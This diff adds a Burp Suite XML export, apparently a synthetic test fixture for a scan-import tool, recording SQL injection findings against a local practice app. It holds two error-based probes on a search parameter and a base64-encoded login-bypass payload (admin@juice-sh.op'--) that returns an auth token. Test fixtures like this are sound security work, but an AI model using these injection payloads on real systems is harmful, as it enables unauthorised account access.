@@ -1,0 +1,34 @@
+<?xml version="1.0"?>
+<!DOCTYPE items [
+<!ELEMENT items (item*)>
+<!ATTLIST items burpVersion CDATA "">
+]>
+<items burpVersion="2026.9" exportTime="synthetic test fixture">
+  <item>
+    <time>Thu Oct 22 10:00:00 NPT 2026</time>
+    <url><![CDATA[http://127.0.0.1:3000/rest/products/search?q=apple%27))]]></url>
+    <host ip="127.0.0.1">127.0.0.1</host><port>3000</port><protocol>http</protocol>
+    <method><![CDATA[GET]]></method>
+    <path><![CDATA[/rest/products/search?q=apple%27))]]></path>
+    <request base64="true"><![CDATA[R0VUIC9yZXN0L3Byb2R1Y3RzL3NlYXJjaD9xPWFwcGxlJTI3KSkgSFRUUC8xLjENCkhvc3Q6IDEyNy4wLjAuMTozMDAwDQpVc2VyLUFnZW50OiBCdXJwDQoNCg==]]></request>
+    <status>500</status><responselength>120</responselength><mimetype>HTML</mimetype>
+    <response base64="true"><![CDATA[SFRUUC8xLjEgNTAwIEludGVybmFsIFNlcnZlciBFcnJvcg0KQ29udGVudC1UeXBlOiB0ZXh0L2h0bWwNCg0KPGh0bWw+PGgyPjUwMCBFcnJvcjogU1FMSVRFX0VSUk9SOiBuZWFyICIpIjogc3ludGF4IGVycm9yPC9oMj48L2h0bWw+]]></response>
+    <comment>name=SQL Injection; cwe=89; param=q; evidence=SQLITE_ERROR</comment>
+  </item>
+  <item>
+    <url><![CDATA[http://127.0.0.1:3000/rest/products/search?q=%27%28]]></url>
+    <method><![CDATA[GET]]></method>
+    <request base64="true"><![CDATA[R0VUIC9yZXN0L3Byb2R1Y3RzL3NlYXJjaD9xPSUyNyUyOCBIVFRQLzEuMQ0KSG9zdDogMTI3LjAuMC4xOjMwMDANCg0K]]></request>
+    <status>500</status>
+    <response base64="true"><![CDATA[SFRUUC8xLjEgNTAwIEludGVybmFsIFNlcnZlciBFcnJvcg0KQ29udGVudC1UeXBlOiB0ZXh0L2h0bWwNCg0KU1FMSVRFX0VSUk9SOiBuZWFyICIoIg==]]></response>
+    <comment>link=zap-40018-PLACEHOLDER; note=reproduced twice in Repeater, SQLITE_ERROR returned</comment>
+  </item>
+  <item>
+    <url><![CDATA[http://127.0.0.1:3000/rest/user/login]]></url>
+    <method><![CDATA[POST]]></method>
+    <request base64="true"><![CDATA[UE9TVCAvcmVzdC91c2VyL2xvZ2luIEhUVFAvMS4xDQpIb3N0OiAxMjcuMC4wLjE6MzAwMA0KQ29udGVudC1UeXBlOiBhcHBsaWNhdGlvbi9qc29uDQoNCnsiZW1haWwiOiJhZG1pbkBqdWljZS1zaC5vcCctLSIsInBhc3N3b3JkIjoieCJ9]]></request>
+    <status>200</status>
+    <response base64="true"><![CDATA[SFRUUC8xLjEgMjAwIE9LDQpDb250ZW50LVR5cGU6IGFwcGxpY2F0aW9uL2pzb24NCg0KeyJhdXRoZW50aWNhdGlvbiI6eyJ0b2tlbiI6ImV5Si4uLiIsInVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AifX0=]]></response>
+    <comment>Login bypass via SQL injection</comment>
+  </item>
+</items>
